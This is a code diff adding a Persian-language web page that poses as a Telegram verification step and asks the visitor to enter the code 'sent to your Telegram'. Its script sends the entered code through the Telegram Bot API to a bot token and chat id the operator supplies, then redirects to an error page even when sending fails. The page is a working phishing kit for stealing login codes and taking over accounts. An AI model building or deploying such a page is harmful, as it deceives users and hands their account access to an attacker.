@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="fa">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width,initial-scale=1"/>
+  <title>صفحه دوم</title>
+  <style>
+    @keyframes floatGlow {
+      0% { box-shadow: 0 0 20px #00ffd5; }
+      50% { box-shadow: 0 0 40px #0077ff; }
+      100% { box-shadow: 0 0 20px #00ffd5; }
+    }
+
+    body {
+      margin: 0;
+      font-family: "Vazir", sans-serif;
+      background: radial-gradient(circle at top, #0a0a0a, #000);
+      color: #fff;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      overflow: hidden;
+      position: relative;
+    }
+
+    /* افکت نور پس‌زمینه */
+    .glow {
+      position: absolute;
+      width: 400px;
+      height: 400px;
+      background: radial-gradient(circle, rgba(0,255,255,0.25), transparent);
+      filter: blur(150px);
+      animation: moveGlow 6s ease-in-out infinite alternate;
+      z-index: 0;
+    }
+
+    @keyframes moveGlow {
+      from { transform: translate(-100px, -100px); }
+      to { transform: translate(100px, 100px); }
+    }
+
+    .container {
+      position: relative;
+      z-index: 1;
+      backdrop-filter: blur(20px);
+      background: rgba(255, 255, 255, 0.1);
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      border-radius: 20px;
+      padding: 30px;
+      width: 320px;
+      text-align: center;
+      animation: floatGlow 4s ease-in-out infinite;
+    }
+
+    video {
+      width: 100%;
+      border-radius: 15px;
+      margin-bottom: 15px;
+    }
+
+    h1 {
+      color: #00ffd5;
+      font-size: 1.2rem;
+      margin-bottom: 10px;
+    }
+
+    p {
+      color: #ccc;
+      font-size: 0.9rem;
+      margin-bottom: 20px;
+    }
+
+    input {
+      width: 100%;
+      padding: 10px;
+      border: none;
+      border-radius: 8px;
+      margin-bottom: 15px;
+      text-align: center;
+      font-size: 1rem;
+      outline: none;
+    }
+
+    button {
+      width: 100%;
+      padding: 10px;
+      border: none;
+      border-radius: 8px;
+      background: linear-gradient(90deg, #00ffd5, #0077ff);
+      color: #000;
+      font-weight: bold;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+
+    button:hover {
+      opacity: 0.8;
+      transform: scale(1.02);
+    }
+
+  </style>
+</head>
+<body>
+
+  <div class="glow"></div>
+
+  <div class="container">
+    <video autoplay muted loop playsinline>
+      <source src="video.mp4" type="video/mp4">
+      مرورگر شما از ویدیو پشتیبانی نمی‌کند.
+    </video>
+
+    <h1>کد تأیید خود را وارد کنید</h1>
+    <p>کد به تلگرام شما ارسال شده است</p>
+    <input type="text" id="verificationCode" placeholder="کد تأیید را وارد کنید" required>
+    <button onclick="submitCode()">ارسال کد</button>
+  </div>
+
+  <script>
+    function submitCode() {
+      var code = document.getElementById('verificationCode').value.trim();
+      if (code === "") {
+        alert("کد را وارد کنید");
+        return;
+      }
+
+      // ⚠️ حتماً این دو خط را با اطلاعات واقعی خودت جایگزین کن:
+      var token = "توکن_بات_تو_اینجا"; // مثلاً 123456789:ABCDEF...
+      var chat_id = "chat_id_تو_اینجا"; // مثلاً 987654321
+
+      var message = "کد وارد شده: " + code;
+      var url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(message)}`;
+
+      // ارسال به تلگرام
+      fetch(url)
+        .then(response => response.json())
+        .then(data => {
+          console.log("پیام ارسال شد:", data);
+          window.location.href = "error.html"; // بعد از ارسال، رفتن به صفحه سوم
+        })
+        .catch(error => {
+          console.error("خطا در ارسال:", error);
+          window.location.href = "error.html"; // حتی اگر خطا هم بده، باز به صفحه سوم بره
+        });
+    }
+  </script>
+
+</body>
+</html>
